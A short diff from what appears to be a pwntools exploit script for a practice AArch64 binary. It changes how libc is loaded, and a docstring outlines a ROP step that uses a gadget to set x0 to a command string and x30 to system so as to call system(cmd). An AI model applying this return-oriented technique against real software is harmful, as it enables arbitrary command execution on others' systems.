@@ -14,7 +14,7 @@ def run_level10() -> bool:
     4) gadget_set_x0 で x0=cmd_lv10（.data のコマンド文字列）, x30=system にして system(cmd) を呼ぶ
     """
     elf = ELF("./hello_aarch64_read", checksec=False)
-    libc = ELF(LIBC_PATH, checksec=False)
+    libc = libc_elf()
     for attempt in range(1, 21):
         io = process("./hello_aarch64_read", stdout=PIPE)
 
